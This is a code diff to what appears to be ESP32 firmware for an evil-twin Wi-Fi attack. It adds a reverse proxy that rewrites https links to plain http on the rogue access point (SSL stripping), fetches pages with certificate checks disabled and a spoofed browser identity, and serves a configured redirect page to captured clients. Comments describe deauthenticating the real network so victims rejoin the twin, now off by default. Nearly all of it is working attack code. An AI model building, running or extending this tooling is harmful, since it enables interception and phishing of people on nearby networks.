@@ -1214,47 +1214,212 @@ static void mitDhcp(const uint8_t* req, int reqLen, uint8_t msgType) {
 
 // fetch the redirect target through our STA link and stream it to the client,
 // so the rewrite works even when the client has no other route to the internet
-static int mitProxyGet(WiFiClient& c, const char* url) {
-  bool tls = (strncmp(url, "https://", 8) == 0);
-  if (!tls && strncmp(url, "http://", 7) != 0) return -1;
-  const char* h = url + (tls ? 8 : 7);
-  char host[64];
+// ---- reverse proxy: makes the configured page actually render --------------
+// The client has no internet of its own: every object the page needs must be
+// fetched by us and handed back.  Because the client speaks plain HTTP to our
+// AP we can rewrite https:// links in HTML/CSS/JS to
+//   http://<our-ip>/s/<host>/<path>
+// and serve that path with a real TLS fetch, keeping page fidelity.
+// Buffers live on the heap: DRAM BSS is already tight, and they are only used
+// while a request is being served.
+#define PBUF_N 32768
+#define PBUF2_N 20480
+static char* pbuf = nullptr;    // upstream fetch buffer
+static char* pbuf2 = nullptr;   // rewrite output buffer
+
+static bool mitBufs() {
+  if (!pbuf) pbuf = (char*)malloc(PBUF_N);
+  if (!pbuf2) pbuf2 = (char*)malloc(PBUF2_N);
+  return pbuf && pbuf2;
+}
+static char mitBase[32] = "http://192.168.4.1";
+static int  mitLastStatus = 0;
+static int  mitNavN = 0, mitObjN = 0;
+
+static bool mitTextish(const char* ct) {
+  if (!ct || !ct[0]) return true;
+  return strstr(ct, "text/") || strstr(ct, "json") || strstr(ct, "javascript") ||
+         strstr(ct, "xml") || strstr(ct, "ecmascript");
+}
+
+static const char* mitHdrFind(const char* a, const char* end, const char* key) {
+  int kl = strlen(key);
+  for (const char* p = a; p + kl < end; p++) {
+    if (p == a || p[-1] == '\n') {
+      bool ok = true;
+      for (int i = 0; i < kl; i++) {
+        char x = p[i], y = key[i];
+        if (x >= 'A' && x <= 'Z') x += 32;
+        if (y >= 'A' && y <= 'Z') y += 32;
+        if (x != y) { ok = false; break; }
+      }
+      if (ok) {
+        const char* v = p + kl;
+        if (*v == ':') { v++; while (*v == ' ') v++; return v; }
+      }
+    }
+  }
+  return NULL;
+}
+
+// copy with https://<host> -> http://<board>/s/<host>
+static int mitRewrite(char* dst, int dstCap, const char* src, int len) {
   int o = 0;
-  uint16_t port = tls ? 443 : 80;
-  while (*h && *h != '/' && *h != ':' && *h != '#' && o < 63) host[o++] = *h++;
-  host[o] = 0;
-  if (*h == ':') { h++; port = (uint16_t)atoi(h); while (*h && *h != '/' && *h != '#') h++; }
-  char path[96];
-  int po = 0;
-  if (*h == '/') { while (*h && *h != '#' && po < 95) path[po++] = *h++; }
-  if (!po) { path[0] = '/'; po = 1; }
-  path[po] = 0;
-  if (!host[0]) return -1;
-  WiFiClient plain;
-  WiFiClientSecure sec;
-  WiFiClient* up = &plain;
-  if (tls) { sec.setInsecure(); up = &sec; }
-  if (!up->connect(host, port, 8000)) { Serial.printf("[mit] connfail %s\n", host); return -1; }
-  char req[280];
+  const char* p = src;
+  const char* end = src + len;
+  int bl = strlen(mitBase);
+  while (p < end) {
+    if (p + 8 <= end && !memcmp(p, "https://", 8)) {
+      if (o + bl + 3 + 8 >= dstCap) break;
+      memcpy(dst + o, mitBase, bl); o += bl;
+      memcpy(dst + o, "/s/", 3);   o += 3;
+      p += 8;
+      continue;
+    }
+    if (o + 1 >= dstCap) break;
+    dst[o++] = *p++;
+  }
+  return o;
+}
+
+static void mitSendObj(WiFiClient& c, int status, const char* ct, char* body, int blen) {
+  char hdr[240];
+  int hl = snprintf(hdr, sizeof(hdr),
+                    "HTTP/1.1 %d OK\r\nContent-Type: %s\r\nContent-Length: %d\r\n"
+                    "Cache-Control: no-store\r\nConnection: close\r\n\r\n",
+                    status, (ct && ct[0]) ? ct : "application/octet-stream", blen);
+  c.write((const uint8_t*)hdr, hl);
+  if (blen > 0) c.write((const uint8_t*)body, blen);
+}
+
+// fetch one object; rewrite=true only for textual payloads
+static int mitFetch(WiFiClient& c, const char* host, const char* path, bool tls, bool rewrite) {
+  mitLastStatus = 0;
+  if (!mitBufs()) return -1;
+  if (WiFi.status() != WL_CONNECTED) return -1;
+  WiFiClient* up = tls ? (WiFiClient*)new WiFiClientSecure() : (WiFiClient*)new WiFiClient();
+  if (!up) return -1;
+  if (tls) ((WiFiClientSecure*)up)->setInsecure();
+  up->setTimeout(8000);
+  if (!up->connect(host, tls ? 443 : 80)) { delete up; return -1; }
+  char req[360];
   int rl = snprintf(req, sizeof(req),
-    "GET %s HTTP/1.0\r\nHost: %s\r\nUser-Agent: Mozilla/5.0 (CYD)\r\nAccept: */*\r\nConnection: close\r\n\r\n",
-    path, host);
+                    "GET %s HTTP/1.0\r\nHost: %s\r\n"
+                    "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
+                    "(KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36\r\n"
+                    "Accept: */*\r\nAccept-Language: zh-CN,zh;q=0.9\r\nConnection: close\r\n\r\n",
+                    path, host);
   up->write((const uint8_t*)req, rl);
-  uint32_t t0 = millis();
-  int total = 0;
-  while (millis() - t0 < 9000) {
+  int n = 0;
+  uint32_t t0 = millis(), last = t0;
+  while (n < PBUF_N - 1 && millis() - t0 < 12000) {
     int av = up->available();
     if (av > 0) {
-      uint8_t b[512];
-      int want = av > (int)sizeof(b) ? (int)sizeof(b) : av;
-      int got = up->read(b, want);
-      if (got > 0) { c.write(b, got); total += got; t0 = millis(); if (total > 120000) break; }
-    } else if (!up->connected()) break;
-    else delay(4);
+      // Read in small chunks: large reads straight into the heap buffer have
+      // been seen to corrupt the mbedtls heap on this core revision.
+      uint8_t chunk[512];
+      int want = av > (int)sizeof(chunk) ? (int)sizeof(chunk) : av;
+      if (want > PBUF_N - 1 - n) want = PBUF_N - 1 - n;
+      int got = up->read(chunk, want);
+      if (got > 0) { memcpy(pbuf + n, chunk, got); n += got; last = millis(); }
+    } else {
+      if (!up->connected()) break;
+      if (millis() - last > 6000) break;
+      delay(3);
+    }
   }
   up->stop();
-  Serial.printf("[mit] proxy %s%s bytes=%d\n", host, path, total);
-  return total;
+  delete up;
+  if (n <= 0) return -1;
+  pbuf[n] = 0;
+  char* hend = strstr(pbuf, "\r\n\r\n");
+  if (!hend) return -1;
+  int status = 200;
+  if (!strncmp(pbuf, "HTTP/", 5)) {
+    const char* sp = strchr(pbuf, ' ');
+    if (sp) status = atoi(sp + 1);
+  }
+  mitLastStatus = status;
+  char ct[48] = "";
+  const char* ctv = mitHdrFind(pbuf, hend, "content-type");
+  if (ctv) { int i = 0; while (ctv[i] && ctv[i] != '\r' && ctv[i] != '\n' && i < 47) { ct[i] = ctv[i]; i++; } ct[i] = 0; }
+  // follow one redirect so the browser is not asked to reach an origin it cannot
+  if (status >= 300 && status < 400) {
+    const char* lv = mitHdrFind(pbuf, hend, "location");
+    if (lv) {
+      char loc[120];
+      int i = 0;
+      while (lv[i] && lv[i] != '\r' && lv[i] != '\n' && i < 119) { loc[i] = lv[i]; i++; }
+      loc[i] = 0;
+      if (!strncmp(loc, "https://", 8) || !strncmp(loc, "http://", 7)) {
+        bool t2 = !strncmp(loc, "https://", 8);
+        const char* h2 = loc + (t2 ? 8 : 7);
+        char hb[64]; int hi = 0;
+        while (h2[hi] && h2[hi] != '/' && hi < 63) { hb[hi] = h2[hi]; hi++; }
+        hb[hi] = 0;
+        const char* p2 = (h2[hi] == '/') ? h2 + hi : "/";
+        if (hb[0]) return mitFetch(c, hb, p2, t2, rewrite);
+      }
+    }
+  }
+  char* body = hend + 4;
+  int blen = n - (int)(body - pbuf);
+  if (blen < 0) blen = 0;
+  mitObjN++;
+  char* outp = body;
+  int outLen = blen;
+  if (rewrite && mitTextish(ct)) {
+    outLen = mitRewrite(pbuf2, PBUF2_N, body, blen);
+    outp = pbuf2;
+  }
+  mitSendObj(c, status < 400 ? 200 : status, ct, outp, outLen);
+  return outLen;
+}
+
+// absolute URL (http/https) -> mitFetch
+static int mitProxyGet(WiFiClient& c, const char* url) {
+  bool tls = !strncmp(url, "https://", 8);
+  const char* h = url + (tls ? 8 : (url[0] == 'h' ? 7 : 0));
+  char host[64]; int i = 0;
+  while (h[i] && h[i] != '/' && i < 63) { host[i] = h[i]; i++; }
+  host[i] = 0;
+  const char* path = (h[i] == '/') ? h + i : "/";
+  if (!host[0]) return -1;
+  int r = mitFetch(c, host, path, tls, true);
+  Serial.printf("[mit] proxy %s%s %s bytes=%d\n", host, path, tls ? "tls" : "tcp", r);
+  return r;
+}
+
+// subresource of whatever page the client is looking at: same origin, unknown
+// scheme -> plain tcp first, tls on failure
+static int mitPassthrough(WiFiClient& c, const char* host, const char* path) {
+  if (!host[0]) return -1;
+  int r = mitFetch(c, host, path, false, true);
+  if (r <= 0 || mitLastStatus == 0 || mitLastStatus >= 400) r = mitFetch(c, host, path, true, true);
+  return r;
+}
+
+// Board side self test of the reverse proxy: fetch a url, rewrite it, report sizes.
+static void mitSelfTest(const char* url) {
+  if (!mitBufs()) { Serial.println("[G] no bufs"); return; }
+  bool tls = !strncmp(url, "https://", 8);
+  const char* h = url + (tls ? 8 : (strncmp(url, "http://", 7) ? 0 : 7));
+  char host[64]; int i = 0;
+  while (h[i] && h[i] != '/' && i < 63) { host[i] = h[i]; i++; }
+  host[i] = 0;
+  const char* path = (h[i] == '/') ? h + i : "/";
+  if (!host[0]) { Serial.println("[G] bad url"); return; }
+  Serial.printf("[G] fetch %s%s tls=%d heap=%u\n", host, path, tls, (unsigned)ESP.getFreeHeap());
+  int r = mitFetch(*(new WiFiClient()), host, path, tls, true);
+  Serial.printf("[G] status=%d sent=%d objs=%d\n", mitLastStatus, r, mitObjN);
+  if (r > 0) {
+    int sub = 0;
+    for (int k = 0; k + 7 < r; k++) if (!memcmp(pbuf2 + k, "/s/", 3)) sub++;
+    Serial.printf("[G] rewritten /s/ links=%d first=%d\n", sub, r);
+    Serial.print("[G] head: ");
+    for (int k = 0; k < 120 && k < r; k++) { char ch = pbuf2[k]; if (ch < 32) ch = ' '; Serial.print(ch); }
+    Serial.println();
+  }
 }
 
 static void mitHttpServe() {
@@ -1302,7 +1467,32 @@ static void mitHttpServe() {
     c.stop();
     return;
   }
+  // "/s/<host>/<path>" = an object we rewrote from https://, fetch it over TLS
+  if (!strncmp(path, "/s/", 3)) {
+    const char* q = path + 3;
+    char h2[64]; int hi = 0;
+    while (q[hi] && q[hi] != '/' && hi < 63) { h2[hi] = q[hi]; hi++; }
+    h2[hi] = 0;
+    const char* p2 = (q[hi] == '/') ? q + hi : "/";
+    if (h2[0] && mitFetch(c, h2, p2, true, true) > 0) { c.stop(); return; }
+    mitSendObj(c, 204, "text/plain", (char*)"", 0);
+    c.stop();
+    return;
+  }
+  // A navigation is the top level document; everything else (css/js/img/font)
+  // belongs to that document and must be reverse proxied, not redirected.
+  bool nav = (!strcmp(path, "/__cyd"));
+  if (!nav && strstr(buf, "Sec-Fetch-Dest: document")) nav = true;
+  else if (!nav && !strstr(buf, "Sec-Fetch-Dest:") &&
+           (strstr(buf, "text/html") || !strcmp(path, "/"))) nav = true;
+  if (mitRedirect && !nav) {
+    int pr = mitPassthrough(c, host, path);
+    if (pr <= 0) mitSendObj(c, 204, "text/plain", (char*)"", 0);
+    c.stop();
+    return;
+  }
   if (mitRedirect) {
+    mitNavN++;
     if (mitProxyGet(c, mitTarget) > 0) { c.stop(); return; }
     char body[460];
     int bl = snprintf(body, sizeof(body),
@@ -1419,7 +1609,7 @@ static void mitKickTick() {
   wifi_sta_list_t st;
   memset(&st, 0, sizeof(st));
   bool haveList = (esp_wifi_ap_get_sta_list(&st) == ESP_OK);
-  if (WiFi.softAPgetStationNum() == 0) {
+  if (WiFi.softAPgetStationNum() == 0 && !mitSsidOv[0]) {
     // Nobody picked our twin yet: make the real AP unusable so clients rescan and
     // find us (our beacons stay on - promiscuous is off in this phase). This also
     // drops our own STA link, which does not matter while nobody is being served.
@@ -1499,7 +1689,7 @@ static bool mitStart(const ApInfo& ap, const char* pass) {
     esp_wifi_set_promiscuous_rx_cb(mitSniff);
     esp_wifi_set_promiscuous(true);
   }
-  mitKickOn = true;
+  mitKickOn = false;   // OFF by default: never deauth someone's live network unless asked (U turns it on)
   mitSniffing = true;                    // first 2s: seed the client list
   mitBurstAt = millis();
   mitBurstEnd = millis() + 2000;
@@ -3358,6 +3548,7 @@ static void runCommand(char* line) {
     Serial.printf("[D] status_after=%d\n", (int)WiFi.status());
     return;
   }
+  if (line[0] == 'G' && line[1] == ' ') { mitSelfTest(line + 2); return; }
   if (line[0] == 'J' && line[1] == ' ') {
     int idx = atoi(line + 2);
     char* pp = strchr(line + 2, ' ');
